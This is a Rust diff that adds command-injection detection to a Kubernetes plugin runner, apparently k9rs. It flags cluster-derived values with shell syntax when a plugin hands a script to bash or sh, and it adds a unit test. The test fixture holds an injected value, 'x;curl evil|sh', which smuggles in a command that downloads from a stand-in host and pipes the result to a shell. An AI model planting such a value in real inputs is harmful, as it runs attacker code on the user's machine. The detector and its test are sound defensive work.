@@ -141,9 +141,93 @@ pub fn build_command(entry: &PluginEntry, vars: &Vars) -> CommandSpec {
     }
 }
 
+fn is_shell(word: &str) -> bool {
+    let base = word.rsplit(['/', '\\']).next().unwrap_or_default();
+    matches!(
+        base,
+        "sh" | "bash" | "zsh" | "dash" | "ash" | "ksh" | "fish"
+    )
+}
+
+/// Does `entry` hand a script to a shell: `bash -c …`, or a shell and `-c`
+/// among the arguments (`kubectl exec … -- sh -c …`)?
+#[must_use]
+pub fn runs_shell_script(entry: &PluginEntry) -> bool {
+    let words: Vec<&str> = std::iter::once(entry.plugin.command.as_str())
+        .chain(entry.plugin.args.iter().map(|a| a.0.as_str()))
+        .collect();
+    let dash_c = |w: &str| w.starts_with('-') && !w.starts_with("--") && w.contains('c');
+    words
+        .iter()
+        .enumerate()
+        .any(|(i, w)| is_shell(w) && words[i + 1..].iter().any(|a| dash_c(a)))
+}
+
+/// Characters a shell takes literally wherever they are pasted. Object names
+/// and namespaces consist of these.
+fn shell_safe(value: &str) -> bool {
+    value
+        .chars()
+        .all(|c| c.is_alphanumeric() || "._-:/@=+,%".contains(c))
+}
+
+/// Values from the cluster (or the filter) that a shell script of `entry`
+/// would run rather than read, as `(variable, value)`. k9s pastes them in
+/// unquoted and so does k9rs, to keep k9s plugins working; quoting cannot be
+/// added safely without knowing where in the script a reference stands. The
+/// caller asks the user instead.
+#[must_use]
+pub fn unsafe_shell_values(entry: &PluginEntry, vars: &Vars) -> Vec<(String, String)> {
+    if !runs_shell_script(entry) {
+        return Vec::new();
+    }
+    let from_cluster = |name: &str| {
+        matches!(name, "NAME" | "NAMESPACE" | "POD" | "FILTER") || name.starts_with("COL-")
+    };
+    let mut found: Vec<(String, String)> = entry
+        .plugin
+        .args
+        .iter()
+        .flat_map(|a| vars.references(&a.0))
+        .filter(|(name, value)| from_cluster(name) && !shell_safe(value))
+        .collect();
+    found.sort();
+    found.dedup();
+    found
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    fn entry(yaml: &str) -> PluginEntry {
+        let plugins = k9rs_config::parse_str::<k9rs_config::k9s::Plugins>("test", yaml)
+            .unwrap()
+            .value;
+        let (set, _) = crate::PluginSet::from_config(&plugins, &[]);
+        set.entries()[0].clone()
+    }
+
+    /// SEC-4.
+    #[test]
+    fn cluster_values_with_shell_syntax_are_reported_for_shell_scripts_only() {
+        let mut vars = Vars::new();
+        vars.set("NAME", "web-1");
+        vars.set("COL-IMAGE", "x;curl evil|sh");
+        vars.set("CONTEXT", "my context");
+        let script = "args: [-c, 'echo $NAME ${col-image} $CONTEXT']";
+        let p = |command: &str, args: &str| {
+            entry(&format!(
+                "plugins: {{p: {{shortCut: Ctrl-T, scopes: [all], command: {command}, {args}}}}}"
+            ))
+        };
+        let bad = vec![("COL-IMAGE".to_owned(), "x;curl evil|sh".to_owned())];
+        assert_eq!(unsafe_shell_values(&p("bash", script), &vars), bad);
+        let nested = "args: [exec, p, --, /bin/sh, -c, 'echo $COL-IMAGE']";
+        assert_eq!(unsafe_shell_values(&p("kubectl", nested), &vars), bad);
+        // Without a shell the value is one argument, whatever it holds.
+        assert!(unsafe_shell_values(&p("echo", "args: ['$COL-IMAGE']"), &vars).is_empty());
+    }
 
     #[test]
     fn splits_like_shell_words_without_expanding() {
